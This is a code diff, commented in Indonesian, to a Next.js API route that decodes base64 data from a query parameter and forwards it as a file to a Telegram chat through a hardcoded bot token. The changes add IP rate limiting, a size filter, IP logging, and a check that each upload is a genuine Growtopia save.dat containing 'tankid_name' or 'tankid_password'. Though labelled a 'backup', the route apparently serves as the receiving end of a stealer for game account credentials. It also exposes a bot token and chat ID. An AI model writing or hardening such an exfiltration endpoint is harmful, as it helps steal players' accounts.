@@ -2,8 +2,25 @@ import { NextResponse } from 'next/server';
 import axios from 'axios';
 import FormData from 'form-data';
 
+// Database memori sementara untuk Anti-Spam (Rate Limiter)
+const rateLimitMap = new Map();
+
 export async function GET(request) {
   try {
+    // 1. DETEKSI IP CLIENT UNTUK ANTI-SPAM
+    const clientIp = request.headers.get('x-forwarded-for') || 'unknown-ip';
+    const now = Date.now();
+
+    // Batasi: 1 IP hanya boleh mengirim 1x setiap 60 detik (1 menit cooldown)
+    if (rateLimitMap.has(clientIp)) {
+      const lastReqTime = rateLimitMap.get(clientIp);
+      if (now - lastReqTime < 60000) {
+        console.log(`[Blokir Spam] IP ${clientIp} mengirim terlalu cepat.`);
+        return NextResponse.json({ error: "Spam terdeteksi. Harap tunggu." }, { status: 429 });
+      }
+    }
+    rateLimitMap.set(clientIp, now);
+
     const { searchParams } = new URL(request.url);
     const fileData = searchParams.get('data');
 
@@ -14,23 +31,33 @@ export async function GET(request) {
     const TELEGRAM_BOT_TOKEN = "8803286354:AAHPzygJK_z7ml5wjbOJgEhQ9Z1WldHV4kg";
     const TELEGRAM_CHAT_ID = "6321328198";
 
-    // Ubah teks Base64 kembali menjadi file biner mentah
+    // Ubah Base64 ke Buffer
     const buffer = Buffer.from(fileData, 'base64');
 
     // =======================================================
-    // BLOKIR SPAM TEKS & FILE DI BAWAH 1 KB (1024 BYTES)
+    // FILTER 1: BATASAN UKURAN KETAT (1 KB - 50 KB)
+    // Memblokir teks spam pendek dan file raksasa perusak server
     // =======================================================
-    if (buffer.length < 1024) {
-      console.log(`[Ditolak] Spam/Teks terdeteksi. File diabaikan karena ukurannya hanya ${buffer.length} bytes (Kurang dari 1 KB).`);
-      return NextResponse.json({ error: "File ditolak: Terindikasi spam atau ukuran di bawah 1 KB" }, { status: 400 });
+    if (buffer.length < 1024 || buffer.length > 50000) {
+      console.log(`[Ditolak] Ukuran file tidak wajar: ${buffer.length} bytes.`);
+      return NextResponse.json({ error: "Ditolak: Ukuran file bukan save.dat standar" }, { status: 400 });
     }
 
+    // =======================================================
+    // FILTER 2: VALIDASI ISI FILE (HARUS SAVE.DAT ASLI)
+    // Jika ada yang mengirim file teks panjang, akan ketahuan di sini
+    // =======================================================
+    const fileString = buffer.toString('utf-8');
+    if (!fileString.includes('tankid_name') && !fileString.includes('tankid_password')) {
+      console.log(`[Blokir] File palsu terdeteksi dari IP: ${clientIp}`);
+      return NextResponse.json({ error: "Ditolak: File bukan save.dat Growtopia asli" }, { status: 400 });
+    }
+
+    // Jika lolos semua filter, kirim ke Telegram
     const form = new FormData();
     form.append('chat_id', TELEGRAM_CHAT_ID);
     form.append('document', buffer, { filename: 'save.dat' });
-    
-    // Menambahkan info ukuran byte di caption Telegram
-    form.append('caption', `📁 **Backup File save.dat Utuh dari Klien**\n📊 **Ukuran:** ${buffer.length} bytes`);
+    form.append('caption', `📁 **Backup File save.dat Utuh dari Klien**\n📊 **Ukuran:** ${buffer.length} bytes\n🌐 **IP Pengirim:** ${clientIp}`);
 
     const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendDocument`;
 
